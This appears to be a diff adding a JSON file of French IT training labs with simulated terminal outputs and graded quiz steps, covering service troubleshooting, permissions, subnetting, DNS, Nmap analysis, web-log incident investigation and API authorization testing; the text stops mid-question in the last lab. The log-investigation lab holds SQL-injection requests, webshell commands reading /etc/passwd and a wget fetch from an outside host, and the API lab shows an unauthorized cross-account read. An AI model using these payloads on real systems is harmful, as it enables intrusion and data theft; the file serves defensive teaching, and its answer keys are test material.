@@ -1,0 +1,331 @@
+{
+  "labs": [
+    {
+      "id": "lab-linux-service",
+      "domain": "linux", "level": 3, "title": "Diagnostiquer un service web en panne",
+      "summary": "Le site interne ne répond plus. Explore le serveur simulé avec les commandes d'un administrateur et trouve la cause.",
+      "scenario": "Tu es connecté en SSH sur srv-web01 (Ubuntu 24.04). Les utilisateurs signalent que http://intranet ne répond plus depuis 9 h. Utilise le terminal simulé (tape « aide » pour la liste des commandes disponibles), puis réponds aux étapes.",
+      "prompt": "admin@srv-web01:~$",
+      "commands": [
+        {"match": "(sudo )?systemctl status (nginx|nginx\\.service)", "hint": "systemctl status nginx", "output": "× nginx.service - A high performance web server and a reverse proxy server\n     Loaded: loaded (/usr/lib/systemd/system/nginx.service; enabled; preset: enabled)\n     Active: failed (Result: exit-code) since Tue 2026-03-10 09:02:11 CET; 47min ago\n    Process: 1822 ExecStartPre=/usr/sbin/nginx -t -q -g daemon on; master_process on; (code=exited, status=1/FAILURE)\n\nmars 10 09:02:11 srv-web01 nginx[1822]: nginx: [emerg] bind() to 0.0.0.0:80 failed (98: Address already in use)\nmars 10 09:02:11 srv-web01 systemd[1]: nginx.service: Failed with result 'exit-code'."},
+        {"match": "(sudo )?journalctl.*-u ?nginx.*", "hint": "journalctl -u nginx", "output": "mars 10 09:02:10 srv-web01 systemd[1]: Starting nginx.service...\nmars 10 09:02:11 srv-web01 nginx[1822]: nginx: [emerg] bind() to 0.0.0.0:80 failed (98: Address already in use)\nmars 10 09:02:11 srv-web01 nginx[1822]: nginx: configuration file /etc/nginx/nginx.conf test failed\nmars 10 09:02:11 srv-web01 systemd[1]: nginx.service: Control process exited, code=exited, status=1/FAILURE"},
+        {"match": "(sudo )?ss -[a-z]*l[a-z]*( .*)?", "hint": "sudo ss -ltnp", "output": "State   Recv-Q  Send-Q  Local Address:Port  Peer Address:Port  Process\nLISTEN  0       128     0.0.0.0:22          0.0.0.0:*          users:((\"sshd\",pid=811,fd=3))\nLISTEN  0       511     0.0.0.0:80          0.0.0.0:*          users:((\"apache2\",pid=1760,fd=4))\nLISTEN  0       4096    127.0.0.1:5432      0.0.0.0:*          users:((\"postgres\",pid=902,fd=6))"},
+        {"match": "(sudo )?nginx -t", "hint": "sudo nginx -t", "output": "nginx: the configuration file /etc/nginx/nginx.conf syntax is ok\nnginx: [emerg] bind() to 0.0.0.0:80 failed (98: Address already in use)\nnginx: configuration file /etc/nginx/nginx.conf test failed"},
+        {"match": "(sudo )?(grep .*apache.*/var/log/apt/history\\.log|cat /var/log/apt/history\\.log|tail .*/var/log/apt/history\\.log|less /var/log/apt/history\\.log)", "hint": "cat /var/log/apt/history.log", "output": "Start-Date: 2026-03-10  08:55:02\nCommandline: apt install php libapache2-mod-php\nRequested-By: stagiaire (1003)\nInstall: apache2:amd64 (2.4.58-1ubuntu8), libapache2-mod-php8.3:amd64 (8.3.6-0ubuntu0.24.04.1), php:amd64 (2:8.3+93ubuntu2)\nEnd-Date: 2026-03-10  08:55:41"},
+        {"match": "(sudo )?systemctl status apache2(\\.service)?", "hint": "systemctl status apache2", "output": "● apache2.service - The Apache HTTP Server\n     Loaded: loaded (/usr/lib/systemd/system/apache2.service; enabled; preset: enabled)\n     Active: active (running) since Tue 2026-03-10 08:55:40 CET; 54min ago"},
+        {"match": "df -h", "hint": "df -h", "output": "Sys. de fichiers Taille Utilisé Dispo Uti% Monté sur\n/dev/sda2           40G     14G   24G  37% /\ntmpfs              1,9G       0  1,9G   0% /dev/shm"},
+        {"match": "free -h", "hint": "free -h", "output": "               total        utilisé      libre     partagé tamp/cache   disponible\nMem:           3,8Gi       1,1Gi       1,2Gi        12Mi       1,5Gi       2,5Gi"},
+        {"match": "uptime", "hint": "uptime", "output": " 09:49:31 up 12 days,  3:11,  1 user,  load average: 0,08, 0,05, 0,01"}
+      ],
+      "steps": [
+        {"prompt": "Pourquoi nginx ne démarre-t-il pas ?", "format": "single",
+         "choices": [
+           {"text": "Le port 80 est déjà occupé par un autre programme", "correct": true, "why": "bind() … Address already in use."},
+           {"text": "La syntaxe de la configuration nginx est invalide", "why": "nginx -t indique « syntax is ok »."},
+           {"text": "Le disque est plein", "why": "df -h montre 37 % d'utilisation."},
+           {"text": "Le serveur manque de mémoire", "why": "2,5 Gi disponibles."}
+         ],
+         "explanation": "Le message « bind() to 0.0.0.0:80 failed (98: Address already in use) » indique qu'un autre processus écoute déjà sur le port 80."},
+        {"prompt": "Quel programme occupe le port 80 ?", "format": "text", "accept": ["apache2?", "httpd"],
+         "explanation": "ss -ltnp montre apache2 (pid 1760) en écoute sur 0.0.0.0:80."},
+        {"prompt": "D'après l'historique APT, que s'est-il passé ce matin ?", "format": "rubric",
+         "rubric": [
+           {"label": "Installation de php + libapache2-mod-php", "weight": 2, "any": ["php", "libapache2", "install"]},
+           {"label": "Apache installé comme dépendance et démarré automatiquement", "weight": 2, "any": ["apache", "dependance", "automatiquement"]},
+           {"label": "Par le stagiaire, juste avant la panne (08:55)", "weight": 1, "any": ["stagiaire", "8:55", "08:55", "avant la panne"]}
+         ],
+         "explanation": "À 08:55, « apt install php libapache2-mod-php » a installé Apache comme dépendance ; Ubuntu l'a démarré automatiquement sur le port 80. Au redémarrage suivant de nginx, le port était pris."},
+        {"prompt": "Quelle correction proposes-tu ? (commandes et précautions)", "format": "rubric",
+         "rubric": [
+           {"label": "Arrêter et désactiver apache2 (ou le désinstaller)", "weight": 3, "any": ["systemctl (stop|disable).*apache", "disable --now apache", "apt (remove|purge).*apache", "arreter apache"]},
+           {"label": "Redémarrer nginx et vérifier", "weight": 2, "any": ["(start|restart).*nginx", "nginx.*(start|restart)", "curl", "verifier"]},
+           {"label": "Si PHP est nécessaire : php-fpm avec nginx au lieu du module Apache", "weight": 1, "any": ["php-fpm", "php8\\.3-fpm", "fpm"]},
+           {"label": "Prévenir/former et documenter (changement non maîtrisé)", "weight": 1, "any": ["documenter", "former", "informer", "procedure", "stagiaire", "changement"]}
+         ],
+         "explanation": "sudo systemctl disable --now apache2 (ou apt purge apache2 si inutile), puis sudo systemctl start nginx et curl -I http://localhost. Si PHP est requis, utiliser php8.3-fpm avec nginx. Enfin, encadrer les changements (droits sudo du stagiaire, procédure de changement)."}
+      ]
+    },
+    {
+      "id": "lab-linux-perms",
+      "domain": "linux", "level": 2, "title": "Utilisateurs, groupes et permissions",
+      "summary": "Mets en place un répertoire partagé pour une équipe en respectant le moindre privilège.",
+      "scenario": "L'équipe compta (alice, bob) doit partager /srv/compta : lecture/écriture pour l'équipe, aucun accès pour les autres. Observe l'état actuel puis réponds.",
+      "prompt": "admin@srv-files:~$",
+      "commands": [
+        {"match": "ls -l[a-z]* /srv/?", "hint": "ls -l /srv", "output": "total 4\ndrwxrwxrwx 2 root root 4096 mars  9 17:20 compta"},
+        {"match": "ls -l[a-z]* /srv/compta/?", "hint": "ls -l /srv/compta", "output": "total 8\n-rw-rw-rw- 1 alice alice 2048 mars  9 17:22 bilan-2025.ods\n-rw-r--r-- 1 bob   bob   1024 mars  9 17:30 notes.txt"},
+        {"match": "getent group compta", "hint": "getent group compta", "output": ""},
+        {"match": "id (alice|bob)", "hint": "id alice", "output": "uid=1001(alice) gid=1001(alice) groupes=1001(alice)"},
+        {"match": "getent passwd (alice|bob)", "hint": "getent passwd alice", "output": "alice:x:1001:1001:Alice Martin,,,:/home/alice:/bin/bash"}
+      ],
+      "steps": [
+        {"prompt": "Quel est le problème de sécurité principal de /srv/compta ?", "format": "single",
+         "choices": [
+           {"text": "Le répertoire est en 777 : tout utilisateur du système peut lire, créer et supprimer des fichiers", "correct": true, "why": "drwxrwxrwx."},
+           {"text": "Le répertoire appartient à root", "why": "C'est normal pour un répertoire partagé, à condition de régler le groupe."},
+           {"text": "notes.txt n'est pas exécutable", "why": "Un document n'a pas à l'être."},
+           {"text": "Aucun problème", "why": "777 expose les données comptables."}
+         ],
+         "explanation": "drwxrwxrwx donne tous les droits à tous les comptes, y compris aux services (www-data) : n'importe quel compte compromis peut lire ou effacer la comptabilité."},
+        {"prompt": "Écris la commande qui crée le groupe compta.", "format": "text", "accept": ["^(sudo )?groupadd compta$", "^(sudo )?addgroup compta$"],
+         "explanation": "sudo groupadd compta (ou addgroup compta sous Debian/Ubuntu)."},
+        {"prompt": "Écris la commande qui ajoute alice au groupe compta sans retirer ses autres groupes.", "format": "text",
+         "accept": ["^(sudo )?usermod (-a -G|-aG|-Ga) compta alice$", "^(sudo )?gpasswd -a alice compta$", "^(sudo )?adduser alice compta$"],
+         "partial": [{"pattern": "usermod -G compta alice", "hint": "Sans -a, -G remplace la liste des groupes."}],
+         "explanation": "sudo usermod -aG compta alice (et de même pour bob). Effectif à la prochaine connexion."},
+        {"prompt": "Donne les commandes pour attribuer /srv/compta au groupe compta, en 2770 (avec le bit setgid). Explique le rôle du bit setgid.", "format": "rubric",
+         "rubric": [
+           {"label": "chgrp/chown vers le groupe compta", "weight": 2, "any": ["chgrp compta", "chown (root)?:compta", "chown .*:compta"]},
+           {"label": "chmod 2770", "weight": 2, "any": ["chmod 2770", "chmod g\\+s"]},
+           {"label": "Setgid : les nouveaux fichiers héritent du groupe du répertoire", "weight": 2, "any": ["herit", "groupe du repertoire", "nouveaux fichiers"]},
+           {"label": "Corriger aussi les fichiers existants (groupe, droits)", "weight": 1, "any": ["existants", "-r", "find", "notes\\.txt", "bilan"]}
+         ],
+         "explanation": "sudo chown root:compta /srv/compta && sudo chmod 2770 /srv/compta. Le bit setgid sur un répertoire fait hériter les nouveaux fichiers du groupe compta (au lieu du groupe principal de leur créateur). Corriger les fichiers existants : sudo chgrp compta /srv/compta/* && sudo chmod 660 /srv/compta/*. Une umask 007 ou des ACL par défaut complètent le dispositif."}
+      ]
+    },
+    {
+      "id": "lab-net-subnet",
+      "domain": "network", "level": 3, "title": "Plan d'adressage VLSM",
+      "summary": "Découpe un bloc /24 pour quatre services de tailles différentes.",
+      "scenario": "On te confie 192.168.20.0/24. Besoins : Production 100 hôtes, Bureaux 50 hôtes, Wi-Fi invités 20 hôtes, liaison routeur-pare-feu 2 hôtes. Attribue les sous-réseaux du plus grand au plus petit, en partant de 192.168.20.0. Tu peux utiliser le terminal (ipcalc simulé).",
+      "prompt": "student@lab:~$",
+      "commands": [
+        {"match": "ipcalc 192\\.168\\.20\\.0/25", "hint": "ipcalc 192.168.20.0/25", "output": "Network:   192.168.20.0/25\nNetmask:   255.255.255.128 = 25\nBroadcast: 192.168.20.127\nHostMin:   192.168.20.1\nHostMax:   192.168.20.126\nHosts/Net: 126"},
+        {"match": "ipcalc 192\\.168\\.20\\.128/26", "hint": "ipcalc 192.168.20.128/26", "output": "Network:   192.168.20.128/26\nNetmask:   255.255.255.192 = 26\nBroadcast: 192.168.20.191\nHostMin:   192.168.20.129\nHostMax:   192.168.20.190\nHosts/Net: 62"},
+        {"match": "ipcalc 192\\.168\\.20\\.192/27", "hint": "ipcalc 192.168.20.192/27", "output": "Network:   192.168.20.192/27\nNetmask:   255.255.255.224 = 27\nBroadcast: 192.168.20.223\nHostMin:   192.168.20.193\nHostMax:   192.168.20.222\nHosts/Net: 30"},
+        {"match": "ipcalc 192\\.168\\.20\\.224/30", "hint": "ipcalc 192.168.20.224/30", "output": "Network:   192.168.20.224/30\nNetmask:   255.255.255.252 = 30\nBroadcast: 192.168.20.227\nHostMin:   192.168.20.225\nHostMax:   192.168.20.226\nHosts/Net: 2"}
+      ],
+      "steps": [
+        {"prompt": "Quel préfixe pour la Production (100 hôtes) ?", "format": "text", "accept": ["^/?25$", "^255\\.255\\.255\\.128$"],
+         "explanation": "2^7 − 2 = 126 ≥ 100, alors que /26 n'offre que 62 hôtes : /25 → 192.168.20.0/25."},
+        {"prompt": "Quelle est l'adresse réseau du sous-réseau Bureaux (50 hôtes) ?", "format": "text", "accept": ["^192\\.168\\.20\\.128(/26)?$"],
+         "explanation": "Après 192.168.20.0/25 (jusqu'à .127), le bloc suivant commence à .128 ; 50 hôtes → /26 (62 hôtes) : 192.168.20.128/26."},
+        {"prompt": "Quelle est l'adresse de diffusion du sous-réseau Wi-Fi invités (20 hôtes, /27) ?", "format": "text", "accept": ["^192\\.168\\.20\\.223$"],
+         "explanation": "Wi-Fi : 192.168.20.192/27 → hôtes .193 à .222, diffusion .223."},
+        {"prompt": "Combien d'adresses restent libres dans le /24 après avoir attribué un /30 à la liaison (192.168.20.224/30) ?", "format": "numeric", "accept": [28],
+         "explanation": "Utilisé : 128 + 64 + 32 + 4 = 228 adresses ; 256 − 228 = 28 adresses libres (192.168.20.228 à .255)."}
+      ]
+    },
+    {
+      "id": "lab-net-dns",
+      "domain": "network", "level": 4, "title": "Panne DNS dans un VLAN",
+      "summary": "Les postes d'un VLAN n'ouvrent plus aucun site. Diagnostique couche par couche.",
+      "scenario": "Tu es sur un poste du VLAN Administration (10.0.11.0/24). Les utilisateurs disent qu'« Internet ne marche plus ». Le serveur DNS interne est 10.0.20.53 (VLAN Serveurs).",
+      "prompt": "admin@pc-adm-12:~$",
+      "commands": [
+        {"match": "ip (-br )?a(ddr)?( show)?", "hint": "ip -br a", "output": "lo        UNKNOWN  127.0.0.1/8 ::1/128\nenp0s31f6 UP       10.0.11.42/24 fe80::3e52:82ff:fe1a:2b3c/64"},
+        {"match": "ip r(oute)?", "hint": "ip route", "output": "default via 10.0.11.1 dev enp0s31f6 proto dhcp src 10.0.11.42 metric 100\n10.0.11.0/24 dev enp0s31f6 proto kernel scope link src 10.0.11.42"},
+        {"match": "ping (-c ?\\d+ )?(8\\.8\\.8\\.8|1\\.1\\.1\\.1)", "hint": "ping -c 2 1.1.1.1", "output": "PING 1.1.1.1 (1.1.1.1) 56(84) bytes of data.\n64 bytes from 1.1.1.1: icmp_seq=1 ttl=56 time=8.21 ms\n64 bytes from 1.1.1.1: icmp_seq=2 ttl=56 time=8.05 ms\n\n--- 1.1.1.1 ping statistics ---\n2 packets transmitted, 2 received, 0% packet loss"},
+        {"match": "ping (-c ?\\d+ )?10\\.0\\.20\\.53", "hint": "ping -c 2 10.0.20.53", "output": "64 bytes from 10.0.20.53: icmp_seq=1 ttl=63 time=0.61 ms\n64 bytes from 10.0.20.53: icmp_seq=2 ttl=63 time=0.58 ms"},
+        {"match": "ping .*[a-z]+\\.[a-z]+", "hint": "ping exemple.fr", "output": "ping: exemple.fr: Échec temporaire dans la résolution du nom"},
+        {"match": "resolvectl( status)?", "hint": "resolvectl status", "output": "Link 2 (enp0s31f6)\n    Current Scopes: DNS\n         Protocols: +DefaultRoute\nCurrent DNS Server: 10.0.20.53\n       DNS Servers: 10.0.20.53"},
+        {"match": "dig( @10\\.0\\.20\\.53)? [a-z.]+( \\+short)?", "hint": "dig @10.0.20.53 exemple.fr", "output": "; <<>> DiG 9.18.28 <<>> @10.0.20.53 exemple.fr\n;; Got answer:\n;; ->>HEADER<<- opcode: QUERY, status: REFUSED, id: 40211\n;; flags: qr rd; QUERY: 1, ANSWER: 0, AUTHORITY: 0, ADDITIONAL: 1\n;; WARNING: recursion requested but not available\n;; SERVER: 10.0.20.53#53(10.0.20.53) (UDP)"},
+        {"match": "dig @1\\.1\\.1\\.1 [a-z.]+( \\+short)?", "hint": "dig @1.1.1.1 exemple.fr", "output": ";; ->>HEADER<<- opcode: QUERY, status: NOERROR, id: 1102\n;; ANSWER SECTION:\nexemple.fr.  300  IN  A  93.184.215.14"},
+        {"match": "cat /tmp/named\\.conf\\.options", "hint": "cat /tmp/named.conf.options (copie fournie par l'équipe serveurs)", "output": "acl internes { 10.0.10.0/24; 10.0.30.0/24; 10.0.20.0/24; };\noptions {\n    directory \"/var/cache/bind\";\n    recursion yes;\n    allow-recursion { internes; };\n    forwarders { 1.1.1.1; 9.9.9.9; };\n};"}
+      ],
+      "steps": [
+        {"prompt": "La connectivité IP vers Internet et vers le serveur DNS fonctionne-t-elle ?", "format": "single",
+         "choices": [
+           {"text": "Oui : les pings vers 1.1.1.1 et 10.0.20.53 répondent", "correct": true, "why": "Le routage et le filtrage ICMP sont fonctionnels."},
+           {"text": "Non, la passerelle est injoignable", "why": "Les pings passent par la passerelle."},
+           {"text": "Non, le poste n'a pas d'adresse IP", "why": "Il a 10.0.11.42/24."}
+         ],
+         "explanation": "Le problème n'est pas la connectivité IP : il est spécifique à la résolution de noms."},
+        {"prompt": "Que signifie la réponse « status: REFUSED » du serveur 10.0.20.53 ?", "format": "single",
+         "choices": [
+           {"text": "Le serveur DNS répond mais refuse de faire la résolution récursive pour ce client", "correct": true, "why": "« recursion requested but not available »."},
+           {"text": "Le port 53 est filtré par un pare-feu", "why": "On aurait un timeout, pas une réponse."},
+           {"text": "Le nom n'existe pas", "why": "Ce serait NXDOMAIN."}
+         ],
+         "explanation": "REFUSED + « recursion requested but not available » : la politique du serveur (allow-recursion) n'autorise pas ce client."},
+        {"prompt": "En lisant la configuration BIND, quelle est la cause exacte ?", "format": "rubric",
+         "rubric": [
+           {"label": "Le sous-réseau 10.0.11.0/24 n'est pas dans l'ACL « internes »", "weight": 3, "any": ["10\\.0\\.11", "pas dans l'acl", "absent", "manque"]},
+           {"label": "Lien avec une renumérotation (10.0.10.0 → 10.0.11.0)", "weight": 1, "any": ["10\\.0\\.10", "renumerot", "change", "ancien"]}
+         ],
+         "explanation": "L'ACL autorise 10.0.10.0/24 (ancien plan du VLAN Administration ?) mais pas 10.0.11.0/24 : les requêtes récursives du VLAN sont refusées."},
+        {"prompt": "Quelle correction et quelles vérifications proposes-tu ?", "format": "rubric",
+         "rubric": [
+           {"label": "Ajouter 10.0.11.0/24 à l'ACL", "weight": 3, "any": ["ajouter.*10\\.0\\.11", "10\\.0\\.11\\.0/24"]},
+           {"label": "Valider (named-checkconf) puis recharger (rndc reload)", "weight": 2, "any": ["named-checkconf", "rndc reload", "reload", "recharger"]},
+           {"label": "Tester depuis un poste (dig @10.0.20.53)", "weight": 1, "any": ["dig", "tester"]},
+           {"label": "Retirer l'ancienne plage si obsolète et documenter", "weight": 1, "any": ["retirer", "obsolete", "document"]}
+         ],
+         "explanation": "Ajouter 10.0.11.0/24 à « acl internes », vérifier avec sudo named-checkconf, appliquer avec sudo rndc reload, tester dig @10.0.20.53 exemple.fr depuis le VLAN, supprimer l'ancienne plage si elle n'existe plus, et intégrer les ACL DNS dans la procédure de renumérotation."}
+      ]
+    },
+    {
+      "id": "lab-sec-nmap",
+      "domain": "security", "level": 3, "title": "Analyser un scan Nmap de laboratoire",
+      "summary": "Interprète le résultat d'un scan de ta VM de lab et priorise les risques.",
+      "scenario": "Dans ton laboratoire isolé (réseau host-only 192.168.56.0/24), tu analyses la VM « target01 » que tu as installée pour t'entraîner. Le terminal ne fait que relire des résultats enregistrés : aucun scan réel n'est lancé.",
+      "prompt": "student@kali-lab:~$",
+      "commands": [
+        {"match": "(sudo )?nmap .*192\\.168\\.56\\.10.*", "hint": "sudo nmap -sV -sC 192.168.56.10", "output": "Nmap scan report for target01 (192.168.56.10)\nPORT     STATE    SERVICE  VERSION\n22/tcp   open     ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13 (Ubuntu Linux; protocol 2.0)\n80/tcp   open     http     Apache httpd 2.4.58 ((Ubuntu))\n|_http-title: Intranet - Connexion\n|_http-git: \n|   192.168.56.10:80/.git/\n|     Git repository found!\n3306/tcp open     mysql    MySQL 8.0.36\n8080/tcp open     http     Jetty 9.4.z\n|_http-title: Jenkins\n| http-robots.txt: 1 disallowed entry\n|_/\n161/udp  filtered snmp"},
+        {"match": "curl .*192\\.168\\.56\\.10/\\.git/config", "hint": "curl http://192.168.56.10/.git/config", "output": "[core]\n\trepositoryformatversion = 0\n[remote \"origin\"]\n\turl = https://deploy:Gh2026!deploy@git.interne.lab/intranet.git\n\tfetch = +refs/heads/*:refs/remotes/origin/*"},
+        {"match": "curl .*192\\.168\\.56\\.10:8080.*", "hint": "curl -I http://192.168.56.10:8080/", "output": "HTTP/1.1 200 OK\nX-Jenkins: 2.401.1\nX-Hudson: 1.395\nSet-Cookie: JSESSIONID.4f2c=node0…; Path=/; HttpOnly"}
+      ],
+      "steps": [
+        {"prompt": "Quels constats sont les plus critiques ? (plusieurs réponses)", "format": "multiple",
+         "choices": [
+           {"text": "Le dépôt .git exposé sur le serveur web", "correct": true, "why": "Il révèle le code source et des identifiants."},
+           {"text": "Jenkins accessible depuis le réseau, en version ancienne", "correct": true, "why": "Interface d'automatisation souvent exploitable (exécution de code)."},
+           {"text": "MySQL exposé sur le réseau", "correct": true, "why": "Une base ne devrait écouter que localement ou sur un réseau dédié."},
+           {"text": "SSH en version 9.6p1", "why": "Version récente et maintenue."}
+         ],
+         "explanation": "Priorité : fuite d'identifiants via .git, puis Jenkins exposé (version 2.401.1 concernée par des vulnérabilités publiées, et accès à des secrets de déploiement), puis MySQL exposé."},
+        {"prompt": "Quelle information sensible le fichier .git/config révèle-t-il ?", "format": "rubric",
+         "rubric": [
+           {"label": "Un identifiant et un mot de passe en clair dans l'URL du dépôt distant", "weight": 3, "any": ["mot de passe", "identifiant", "deploy", "credential", "en clair"]},
+           {"label": "Risque : accès au serveur Git interne / code", "weight": 1, "any": ["acces", "git\\.interne", "depot", "code"]}
+         ],
+         "explanation": "L'URL contient deploy:Gh2026!deploy : des identifiants du serveur Git interne, utilisables pour accéder au code (et souvent réutilisés ailleurs)."},
+        {"prompt": "Rédige les recommandations défensives pour l'administrateur de target01.", "format": "rubric",
+         "rubric": [
+           {"label": "Interdire l'accès aux répertoires .git (ou ne pas déployer le .git)", "weight": 2, "any": ["\\.git", "deny", "redirectmatch", "ne pas deployer"]},
+           {"label": "Révoquer/changer le mot de passe exposé et utiliser des jetons/clés", "weight": 2, "any": ["revoq", "changer le mot de passe", "rotation", "jeton", "cle de deploiement"]},
+           {"label": "Restreindre Jenkins (réseau d'admin/VPN) et le mettre à jour", "weight": 2, "any": ["jenkins", "mettre a jour", "mise a jour", "restreindre", "vpn"]},
+           {"label": "MySQL en écoute locale ou filtrée", "weight": 1, "any": ["mysql", "bind-address", "127\\.0\\.0\\.1", "filtr"]}
+         ],
+         "explanation": "Bloquer .git (Apache : RedirectMatch 404 /\\.git ; mieux : déployer sans le dossier .git), révoquer le mot de passe exposé et utiliser des clés de déploiement en lecture seule, mettre à jour Jenkins et le restreindre au réseau d'administration, MySQL en bind-address 127.0.0.1 ou filtré par pare-feu."}
+      ]
+    },
+    {
+      "id": "lab-sec-logs",
+      "domain": "security", "level": 4, "title": "Investigation sur des journaux web",
+      "summary": "Reconstitue une tentative d'intrusion à partir des journaux d'accès Apache.",
+      "scenario": "L'alerte SIEM signale un volume anormal de requêtes sur le site intranet. Tu as une copie du journal d'accès (lecture simulée).",
+      "prompt": "analyste@soc:~/cas-4512$",
+      "commands": [
+        {"match": "(cat|less|head|tail)( -n ?\\d+)? access\\.log", "hint": "head access.log", "output": "198.51.100.23 - - [12/Mar/2026:02:10:01 +0100] \"GET /robots.txt HTTP/1.1\" 200 68 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:10:03 +0100] \"GET /admin/ HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:11:40 +0100] \"GET /products.php?id=1' HTTP/1.1\" 500 912 \"-\" \"sqlmap/1.8\"\n198.51.100.23 - - [12/Mar/2026:02:11:41 +0100] \"GET /products.php?id=1 AND 1=1 HTTP/1.1\" 200 5123 \"-\" \"sqlmap/1.8\"\n198.51.100.23 - - [12/Mar/2026:02:11:41 +0100] \"GET /products.php?id=1 AND 1=2 HTTP/1.1\" 200 1830 \"-\" \"sqlmap/1.8\"\n198.51.100.23 - - [12/Mar/2026:02:14:12 +0100] \"GET /products.php?id=1 UNION ALL SELECT login,password_hash,3 FROM users-- - HTTP/1.1\" 200 9876 \"-\" \"sqlmap/1.8\"\n198.51.100.23 - - [12/Mar/2026:02:31:05 +0100] \"POST /admin/login.php HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:31:07 +0100] \"GET /admin/dashboard.php HTTP/1.1\" 200 14022 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:33:51 +0100] \"POST /admin/upload.php HTTP/1.1\" 200 211 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:34:02 +0100] \"GET /uploads/img_7781.php?c=id HTTP/1.1\" 200 54 \"-\" \"Mozilla/5.0\""},
+        {"match": "grep .*sqlmap.* access\\.log( \\| wc -l)?", "hint": "grep -c sqlmap access.log", "output": "1214"},
+        {"match": "grep .*(uploads|img_7781).* access\\.log", "hint": "grep uploads access.log", "output": "198.51.100.23 - - [12/Mar/2026:02:34:02 +0100] \"GET /uploads/img_7781.php?c=id HTTP/1.1\" 200 54 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:34:30 +0100] \"GET /uploads/img_7781.php?c=cat%20/etc/passwd HTTP/1.1\" 200 1987 \"-\" \"Mozilla/5.0\"\n198.51.100.23 - - [12/Mar/2026:02:36:12 +0100] \"GET /uploads/img_7781.php?c=wget%20http://203.0.113.66/x.sh HTTP/1.1\" 200 0 \"-\" \"Mozilla/5.0\""}
+      ],
+      "steps": [
+        {"prompt": "Remets les phases de l'attaque dans l'ordre : quelle est la première technique exploitée avec succès ?", "format": "single",
+         "choices": [
+           {"text": "Injection SQL sur products.php (extraction des empreintes de mots de passe)", "correct": true, "why": "La requête UNION renvoie 9876 octets : données extraites."},
+           {"text": "Téléversement de fichier", "why": "Il vient après l'accès admin."},
+           {"text": "Force brute SSH", "why": "Aucune trace SSH ici."},
+           {"text": "XSS", "why": "Aucune charge JavaScript."}
+         ],
+         "explanation": "Chronologie : reconnaissance (robots.txt, /admin/), injection SQL (sqlmap, UNION SELECT login,password_hash), connexion admin (02:31), téléversement d'un webshell (02:33), exécution de commandes (02:34), téléchargement d'un script (02:36)."},
+        {"prompt": "Quel fichier constitue un webshell et quelle preuve montre qu'il a fonctionné ?", "format": "rubric",
+         "rubric": [
+           {"label": "/uploads/img_7781.php", "weight": 2, "any": ["img_7781"]},
+           {"label": "Réponses 200 avec contenu aux commandes (id, cat /etc/passwd)", "weight": 2, "any": ["200", "/etc/passwd", "\\bid\\b", "commande", "1987"]}
+         ],
+         "explanation": "img_7781.php exécute le paramètre c : les réponses 200 de 54 octets (sortie de id) et 1987 octets (/etc/passwd) prouvent l'exécution de commandes."},
+        {"prompt": "Quelles actions de réponse immédiates recommandes-tu ?", "format": "rubric",
+         "rubric": [
+           {"label": "Isoler/contenir le serveur et bloquer les IP 198.51.100.23 et 203.0.113.66", "weight": 2, "any": ["isoler", "contenir", "bloquer", "198\\.51\\.100\\.23", "203\\.0\\.113\\.66"]},
+           {"label": "Préserver les preuves (copie du webshell, journaux, mémoire)", "weight": 2, "any": ["preserv", "preuve", "copie", "memoire"]},
+           {"label": "Rechercher x.sh et toute persistance", "weight": 2, "any": ["x\\.sh", "persistance", "cron", "processus"]},
+           {"label": "Réinitialiser les mots de passe (empreintes volées) et corriger l'injection SQL et l'upload", "weight": 2, "any": ["mot de passe", "reinitialis", "parametr", "upload", "corriger"]},
+           {"label": "Évaluer la fuite de données / notification (RGPD)", "weight": 1, "any": ["rgpd", "cnil", "notification", "donnees personnelles", "fuite"]}
+         ],
+         "explanation": "Contenir (isoler le serveur, bloquer les IP), préserver les preuves, chercher ce que x.sh a fait (processus, cron, utilisateurs, connexions sortantes), considérer les mots de passe des utilisateurs comme compromis (réinitialisation), corriger products.php (requêtes paramétrées) et upload.php (liste blanche, stockage hors webroot), évaluer l'obligation de notification CNIL."}
+      ]
+    },
+    {
+      "id": "lab-dev-api",
+      "domain": "dev", "level": 3, "title": "Tester une API REST",
+      "summary": "Explore une API de commandes avec curl et repère un défaut d'autorisation.",
+      "scenario": "Tu testes en préproduction l'API de commandes (https://api.preprod.lab). Tu es connecté avec le compte client n°42 (jeton déjà défini dans $TOKEN).",
+      "prompt": "dev@poste:~$",
+      "commands": [
+        {"match": "curl .*api\\.preprod\\.lab/orders/?(\\s.*)?$", "hint": "curl -H \"Authorization: Bearer $TOKEN\" https://api.preprod.lab/orders", "output": "HTTP/2 200\ncontent-type: application/json\n\n[{\"id\": 1042, \"customer_id\": 42, \"total\": 89.9, \"status\": \"shipped\"}, {\"id\": 1057, \"customer_id\": 42, \"total\": 12.5, \"status\": \"pending\"}]"},
+        {"match": "curl .*api\\.preprod\\.lab/orders/1042.*", "hint": "curl -H \"Authorization: Bearer $TOKEN\" https://api.preprod.lab/orders/1042", "output": "HTTP/2 200\n\n{\"id\": 1042, \"customer_id\": 42, \"total\": 89.9, \"status\": \"shipped\", \"address\": \"12 rue des Lilas, Lyon\"}"},
+        {"match": "curl .*api\\.preprod\\.lab/orders/1043.*", "hint": "curl -H \"Authorization: Bearer $TOKEN\" https://api.preprod.lab/orders/1043", "output": "HTTP/2 200\n\n{\"id\": 1043, \"customer_id\": 77, \"total\": 340.0, \"status\": \"shipped\", \"address\": \"3 avenue Foch, Paris\", \"phone\": \"06 12 34 56 78\"}"},
+        {"match": "curl -X DELETE .*api\\.preprod\\.lab/orders/1057.*", "hint": "curl -X DELETE -H \"Authorization: Bearer $TOKEN\" https://api.preprod.lab/orders/1057", "output": "HTTP/2 204"},
+        {"match": "curl (?!.*Authorization).*api\\.preprod\\.lab/orders.*", "hint": "curl https://api.preprod.lab/orders (sans jeton)", "output": "HTTP/2 401\nwww-authenticate: Bearer\n\n{\"error\": \"authentication required\"}"}
+      ],
+      "steps": [
+        {"prompt": "L'API vérifie-t-elle l'authentification ?", "format": "single",
+         "choices": [
